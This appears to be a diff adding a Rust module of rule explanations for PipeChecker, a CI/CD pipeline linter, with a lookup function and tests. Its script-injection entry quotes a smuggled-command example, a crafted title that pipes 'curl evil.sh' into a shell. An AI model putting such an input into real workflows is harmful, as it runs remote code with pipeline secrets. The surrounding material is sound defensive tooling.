@@ -1,0 +1,286 @@
+//! What each rule means, in a few sentences: the text behind `--explain` and the findings browser's `x`.
+
+use crate::rule_codes;
+
+/// One rule's explanation.
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+pub struct Explanation {
+    pub code: &'static str,
+    pub title: &'static str,
+    pub detail: &'static str,
+}
+
+const TABLE: &[(&str, &str, &str)] = &[
+        (
+            rule_codes::EMPTY_PIPELINE,
+            "Pipeline has no jobs defined",
+            "Every CI/CD pipeline must define at least one job. An empty pipeline \
+             will fail immediately when triggered. Add a 'jobs:' block with at \
+             least one job entry.",
+        ),
+        (
+            rule_codes::DUPLICATE_JOB_ID,
+            "Duplicate job ID",
+            "Each job in a pipeline must have a unique identifier. Duplicate IDs \
+             cause ambiguous dependency references and will be rejected by most CI \
+             providers. Rename one of the duplicate jobs.",
+        ),
+        (
+            rule_codes::EMPTY_JOB_STEPS,
+            "Job has no steps",
+            "A job with no steps does no work. This is usually a mistake — either \
+             you forgot to add steps, or you should remove the job entirely.",
+        ),
+        (
+            rule_codes::MISSING_DEPENDENCY,
+            "Job depends on non-existent job",
+            "A job listed in 'needs:' does not exist. This will cause the pipeline \
+             to fail at startup. Either add the missing job or remove the dependency.",
+        ),
+        (
+            rule_codes::CIRCULAR_DEPENDENCY,
+            "Circular dependency detected",
+            "Two or more jobs form a dependency cycle (A needs B, B needs A). \
+             The pipeline can never start because each job is waiting for another. \
+             Remove one of the edges in the cycle to break it.",
+        ),
+        (
+            rule_codes::HARDCODED_SECRET,
+            "Hardcoded secret in env var",
+            "An environment variable name or value looks like it contains a secret \
+             (API key, token, password). Hardcoded secrets are committed to version \
+             control and are a serious security risk. Use '${{ secrets.YOUR_SECRET }}' \
+             instead and store the value in your repository's secret settings. \
+             Detection uses a small neural network and a tree forest embedded in pipechecker \
+             (a multilayer perceptron and gradient-boosted trees over character patterns of \
+             the value, trained offline; their scores are averaged) together with \
+             exact rules that skip references, numbers, versions and hashes. It also checks \
+             action inputs (with:). The score is shown in the message. Turn it off with \
+             'ml_secret_detection: false' in .pipecheckerrc.yml to use the original heuristic. \
+             See docs/ML_SECRET_DETECTOR.md.",
+        ),
+        (
+            rule_codes::SECRET_REFERENCE,
+            "Secret reference in run block",
+            "Informational: a step references a secret via '${{ secrets.X }}'. \
+             Ensure the secret is configured in your repository or organisation settings. \
+             Off by default because it is noise on most projects; turn it on with \
+             'PC007: info' under 'rules:' in .pipecheckerrc.yml.",
+        ),
+        (
+            rule_codes::UNDECLARED_ENV_VAR,
+            "Undeclared environment variable referenced",
+            "A step references '${{ env.X }}' but X is not declared in any 'env:' \
+             block at the pipeline, job, or step level. This will expand to an empty \
+             string at runtime, which is almost never intentional. Declare the variable \
+             in an appropriate 'env:' block.",
+        ),
+        (
+            rule_codes::UNPINNED_ACTION,
+            "Unpinned GitHub Action",
+            "An action is referenced without a version tag (e.g. 'uses: actions/checkout'). \
+             Without a pin, the action can change silently on the next run, breaking \
+             your pipeline or introducing security issues. Add '@v4' (or a specific SHA) \
+             to pin the version.",
+        ),
+        (
+            rule_codes::DOCKER_LATEST_TAG,
+            "Docker image uses :latest tag",
+            "Using ':latest' makes builds non-reproducible — the image can change on \
+             any push. Pin to a specific version tag (e.g. 'node:24-alpine') to ensure \
+             consistent behaviour. Run 'pipechecker --fix' to apply known pinned versions \
+             automatically.",
+        ),
+        (
+            rule_codes::MISSING_TIMEOUT,
+            "Job has no timeout",
+            "A job without a timeout can run indefinitely if it hangs, wasting CI \
+             minutes and blocking other runs. Add 'timeout-minutes: 30' (GitHub \
+             Actions) or 'timeout: 30m' (GitLab CI) to the job. Reported as Info; use \
+             'PC011: warning' under 'rules:' in .pipecheckerrc.yml to make it count \
+             with --strict or --ci. CircleCI has no job-level timeout setting, so it \
+             is not checked there.",
+        ),
+        (
+            rule_codes::MISSING_TRIGGER,
+            "Workflow missing 'on' trigger",
+            "A GitHub Actions workflow without an 'on:' block will never be triggered \
+             automatically. Add at least one trigger such as 'on: push' or \
+             'on: [push, pull_request]'.",
+        ),
+        (
+            rule_codes::MISSING_RUNS_ON,
+            "Job missing 'runs-on'",
+            "GitHub Actions requires every job to specify where it runs via 'runs-on:' \
+             (e.g. 'runs-on: ubuntu-latest'). Without this field the workflow is invalid.",
+        ),
+        (
+            rule_codes::MISSING_PERMISSIONS,
+            "Missing permissions declaration",
+            "A GitHub Actions job without an explicit 'permissions:' block inherits \
+             the repository-level GITHUB_TOKEN permissions, which may be 'write-all' \
+             by default. This violates the principle of least privilege and can allow \
+             a compromised action to write to your repository. Add a 'permissions:' \
+             block to each job (or at the top level) to restrict access. The suggestion \
+             names the scopes the job's actions and commands need at least (from a lookup \
+             table of what well-known actions require); it is a starting point, not a \
+             promise that the job will pass. \
+             See: https://docs.github.com/en/actions/security-guides/automatic-token-authentication",
+        ),
+        (
+            rule_codes::INVALID_YAML,
+            "Invalid YAML syntax",
+            "The file is not valid YAML. Fix syntax errors (unclosed brackets, bad \
+             indentation, reserved characters) before running other checks. \
+             Tools like 'yamllint' can help locate the exact problem.",
+        ),
+        (
+            rule_codes::CONCURRENCY_CANCEL_MISSING,
+            "Concurrency group missing 'cancel-in-progress'",
+            "When using 'concurrency:' to limit concurrent workflow runs, it is highly \
+             recommended to set 'cancel-in-progress: true'. Without it, new runs will \
+             queue up rather than cancelling outdated runs, wasting CI minutes.",
+        ),
+        (
+            rule_codes::CACHE_STATIC_KEY,
+            "Cache action uses static key without 'hashFiles'",
+            "Using actions/cache with a static string key means the cache is never \
+             automatically invalidated when your dependencies change. Include \
+             '${{ hashFiles(...) }}' in the key to ensure fresh caches.",
+        ),
+        (
+            rule_codes::ARTIFACT_NO_RETENTION,
+            "Upload-artifact missing 'retention-days'",
+            "The actions/upload-artifact action retains artifacts for 90 days by default. \
+             This quickly consumes repository storage quotas. Add 'retention-days: 7' \
+             (or another low number) to save space.",
+        ),
+        (
+            rule_codes::DEPRECATED_ACTION,
+            "Deprecated GitHub Actions feature",
+            "This workflow uses a deprecated GitHub Actions feature. 'set-output' and \
+             'save-state' commands are deprecated — use '$GITHUB_OUTPUT' and \
+             '$GITHUB_STATE' environment files instead. Node.js 20 and older are \
+             end-of-life — upgrade to node:22 or later. Old action versions (@v1, @v2) \
+             may have security vulnerabilities.",
+        ),
+        (
+            rule_codes::EXCESSIVE_TIMEOUT,
+            "Excessive job timeout",
+            "This job has a timeout exceeding 60 minutes. Excessive timeouts waste CI \
+             minutes and may indicate a configuration problem. Consider reducing the \
+             timeout or splitting the job into smaller units.",
+        ),
+        (
+            rule_codes::MISSING_CONCURRENCY,
+            "Missing concurrency group",
+            "This workflow has no 'concurrency:' group. Without concurrency control, \
+             multiple runs of the same workflow can execute simultaneously, wasting CI \
+             minutes. Add a concurrency group with 'cancel-in-progress: true' to \
+             automatically cancel outdated runs.",
+        ),
+        (
+            rule_codes::LARGE_MATRIX_NO_FAILFAST,
+            "Large matrix without fail-fast",
+            "This matrix strategy has more than 9 combinations without 'fail-fast: false'. \
+             A failing job in a large matrix will cancel all other jobs, potentially hiding \
+             useful test results. Consider adding 'fail-fast: false' for large matrices.",
+        ),
+        (
+            rule_codes::PR_TARGET_INSECURE,
+            "Insecure pull_request_target usage",
+            "This workflow uses 'pull_request_target' with 'actions/checkout'. This is a \
+             known security vulnerability pattern — pull_request_target runs with write \
+             permissions and can leak secrets to attacker-controlled PRs. If you need to \
+             check out PR code, use 'pull_request' instead, or carefully restrict the \
+             ref: to a fixed branch.",
+        ),
+        (
+            rule_codes::TIMEOUT_TOO_LOOSE,
+            "Timeout far longer than observed run times",
+            "Opt-in (needs --run-history). The job's timeout-minutes is at least 10x longer than \
+             how long this workflow actually runs, so a hung run would waste up to that many runner \
+             minutes before stopping. The reference is the 95th-percentile run time for a single \
+             unconditional job, and the longest observed run otherwise (a job that runs only on some \
+             triggers would look short). Nothing is flagged if any run, cancelled ones included, lasted \
+             at least half the timeout. A data-driven check derived from run-history analysis, not a \
+             learned model. Produce the history with: gh api -X GET repos/OWNER/REPO/actions/workflows/FILE/runs \
+             -f status=completed -f per_page=100 --jq '[.workflow_runs[] | {conclusion, event, \
+             attempt: .run_attempt, duration_seconds: ((.updated_at|fromdate) - (.run_started_at|fromdate))}]'",
+        ),
+        (
+            rule_codes::UNKNOWN_KEY,
+            "Unknown top-level key",
+            "The file has a top-level key this CI system does not define. It is usually a typo \
+             (for example 'job:' instead of 'jobs:') or a setting that was moved. Check the \
+             spelling against the provider's documentation. Keys that start with '.' are treated as \
+             hidden templates and are not reported.",
+        ),
+        (
+            rule_codes::MISSING_KEY,
+            "A key this CI system expects is missing",
+            "A setting that the provider requires or recommends is absent: 'stages' in GitLab CI, \
+             'version' in CircleCI, or an executor for a CircleCI job. Add it, or silence this \
+             rule with `PC027: off` in .pipecheckerrc.yml if you rely on the provider's default.",
+        ),
+        (
+            rule_codes::GITLAB_INCLUDE,
+            "GitLab include needs a look",
+            "A GitLab 'include:' entry points at a local file that does not exist, or at a remote or \
+             project file that PipeChecker cannot read from here, so the jobs inside it were not \
+             checked. For local includes fix the path; for remote ones make sure the address works \
+             in your runner and consider 'allow_failure' for resilience.",
+        ),
+        (
+            rule_codes::SCRIPT_INJECTION,
+            "Script injection",
+            "A '${{ ... }}' expression that an outsider controls (a pull request or issue title or \
+             body, a branch name, a commit message, a comment) is written straight into a 'run:' \
+             script or a github-script 'script:'. The value is pasted into the script text before \
+             it runs, so a crafted title like \"; curl evil.sh | sh; \" runs commands with the \
+             workflow's permissions and secrets. Pass the value through an environment variable \
+             ('env: TITLE: ${{ ... }}' and use \"$TITLE\" in the script), which the shell reads as \
+             data. Branch and tag names, workflow_dispatch inputs and repository_dispatch payloads \
+             are reported at Info level, since setting them needs push or write access. Exact rule; \
+             turn it off with `PC029: off` in .pipecheckerrc.yml.",
+        ),
+];
+
+/// The explanation for a rule code (any letter case), or `None` for a code that does not exist.
+pub fn rule(code: &str) -> Option<Explanation> {
+    let upper = code.to_uppercase();
+    TABLE
+        .iter()
+        .find(|(c, _, _)| *c == upper)
+        .map(|&(code, title, detail)| Explanation {
+            code,
+            title,
+            detail,
+        })
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn every_rule_code_has_an_explanation() {
+        for code in rule_codes::ALL {
+            let e = rule(code).unwrap_or_else(|| panic!("{code} has no explanation"));
+            assert_eq!(e.code, *code);
+            assert!(!e.title.is_empty() && e.detail.len() > 40, "{code}");
+        }
+        assert_eq!(
+            TABLE.len(),
+            rule_codes::ALL.len(),
+            "a rule is listed twice or is not a rule"
+        );
+    }
+
+    #[test]
+    fn the_letter_case_does_not_matter_and_an_unknown_code_is_none() {
+        assert_eq!(rule("pc006"), rule("PC006"));
+        assert!(rule("PC024").is_none(), "PC024 is retired");
+        assert!(rule("nope").is_none());
+    }
+}
